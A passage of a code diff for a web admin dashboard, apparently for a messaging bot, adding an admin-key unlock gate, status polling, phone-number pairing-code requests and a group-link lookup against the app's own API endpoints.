+      const timer = setTimeout(() => controller.abort(), timeoutMs);
       try {
-        if (!state.unlocked) {
-          if (state.view === "get-access") {
-            renderGetAccess();
-          } else {
-            state.view = "gate";
-            renderGate();
-          }
+        return await fetch(url, { ...options, signal: controller.signal });
+      } finally {
+        clearTimeout(timer);
+      }
+    }
+
+    async function unlockDashboard() {
+      if (isUnlocking) return;
+      const candidate = gateKeyInput.value.trim();
+
+      if (!candidate) {
+        gateMsg.textContent = "Access denied: enter admin key.";
+        return;
+      }
+
+      isUnlocking = true;
+      unlockBtn.disabled = true;
+      unlockBtn.textContent = "Checking...";
+      gateMsg.textContent = "";
+
+      try {
+        const res = await fetchWithTimeout("/api/status", {
+          headers: { "x-api-key": candidate }
+        });
+
+        let data = {};
+        try {
+          data = await res.json();
+        } catch {
+          data = {};
+        }
+
+        if (res.status === 401 || !res.ok) {
+          gateMsg.textContent = data.message || "Access denied: invalid admin key.";
           return;
         }
 
-        updateChrome();
+        adminKey = candidate;
+        gateMsg.textContent = "";
+        gateScreen.classList.add("hidden");
+        mainShell.classList.remove("locked");
+        applyStatus(data);
+      } catch (err) {
+        gateMsg.textContent = err?.name === "AbortError"
+          ? "Request timed out. Server may be waking up—try again."
+          : "Access denied: server error.";
+      } finally {
+        isUnlocking = false;
+        unlockBtn.disabled = false;
+        unlockBtn.textContent = "Unlock";
+      }
+    }
 
-        if (state.view === "item" && state.activeCategory && state.activeItem) {
-          tierBadgeEl.textContent = "CODE VIEWER";
-          backBtn.hidden = false;
-          breadcrumbEl.textContent = `C8 CORE / ${state.activeCategory.title} / ${state.activeItem.title}`;
+    unlockBtn.addEventListener("click", unlockDashboard);
+    gateKeyInput.addEventListener("keydown", (e) => {
+      if (e.key === "Enter") unlockDashboard();
+    });
 
-          viewEl.innerHTML = `
-            <div class="car
+    document.getElementById("lockBtn").addEventListener("click", () => {
+      adminKey = "";
+      gateKeyInput.value = "";
+      gateMsg.textContent = "";
+      mainShell.classList.add("locked");
+      gateScreen.classList.remove("hidden");
+    });
+
+    document.getElementById("otherToolsBtn").addEventListener("click", () => {
+      toolsModal.classList.add("open");
+    });
+
+    document.getElementById("closeToolsBtn").addEventListener("click", () => {
+      toolsModal.classList.remove("open");
+    });
+
+    toolsModal.addEventListener("click", (e) => {
+      if (e.target === toolsModal) toolsModal.classList.remove("open");
+    });
+
+    function applyStatus(data) {
+      const live = Boolean(data.connected);
+      statusLed.className = "led " + (live ? "live" : "down");
+      statusText.textContent = live ? "Connected" : "Disconnected";
+
+      if (live) {
+        pairBox.innerHTML = '<div class="ok">Connected.</div>';
+      } else if (data.pairingCode && !activeCode) {
+        activeCode = data.pairingCode;
+        pairBox.innerHTML = `<div class="muted">Code:</div><div class="code-out">${esc(activeCode)}</div>`;
+      }
+    }
+
+    async function refreshStatus() {
+      if (!adminKey) return;
+      try {
+        const res = await fetchWithTimeout("/api/status", { headers: headers() });
+        if (res.status === 401) {
+          document.getElementById("lockBtn").click();
+          return;
+        }
+        const data = await res.json();
+        applyStatus(data);
+      } catch {
+        statusLed.className = "led down";
+        statusText.textContent = "Offline";
+      }
+    }
+
+    document.getElementById("syncBtn").addEventListener("click", async () => {
+      await refreshStatus();
+      notify("Synced");
+    });
+
+    document.getElementById("pairBtn").addEventListener("click", async () => {
+      const phone = document.getElementById("phoneInput").value.replace(/\D/g, "");
+      if (phone.length < 8 || phone.length > 15) {
+        pairBox.innerHTML = '<span class="err">Enter valid number with country code.</span>';
+        return;
+      }
+
+      pairBox.innerHTML = '<span class="muted">Requesting code...</span>';
+      activeCode = "";
+
+      try {
+        const res = await fetchWithTimeout("/api/pair", {
+          method: "POST",
+          headers: headers(),
+          body: JSON.stringify({ phone })
+        }, 15000);
+        const data = await res.json();
+
+        if (!res.ok || !data.success) {
+          pairBox.innerHTML = `<span class="err">${esc(data.message || "Pairing failed.")}</span>`;
+          return;
+        }
+
+        if (data.alreadyConnected) {
+          pairBox.innerHTML = '<div class="ok">Already connected.</div>';
+          await refreshStatus();
+          return;
+        }
+
+        activeCode = data.code || "";
+        pairBox.innerHTML = `
+          <div class="ok">Pairing Code</div>
+          <div class="code-out">${esc(activeCode)}</div>
+        `;
+      } catch {
+        pairBox.innerHTML = '<span class="err">Pairing timed out or failed.</span>';
+      }
+    });
+
+    document.getElementById("copyCodeBtn").addEventListener("click", async () => {
+      if (!activeCode) return notify("No code yet");
+      await navigator.clipboard.writeText(activeCode);
+      notify("Code copied");
+    });
+
+    document.getElementById("lookupBtn").addEventListener("click", async () => {
+      const link = document.getElementById("linkInput").value.trim();
+      if (!link) {
+        lookupBox.innerHTML = '<span class="err">Paste a group link first.</span>';
+        return;
+      }
+
+      lookupBox.innerHTML = '<span class="muted">Looking up...</span>';
+      resolvedGroup = null;
+
+      try {
+        const res = await fetchWithTimeout("/api/lookup-group", {
+          method: "POST",
+          headers: headers(),
+          body: JSON.stringify({ link })
+        });
+        const data = await res.json();
+
+        if (!res.ok || !data.success || !data.jid) {
+          lookupBox.innerHTML = `<span class="er
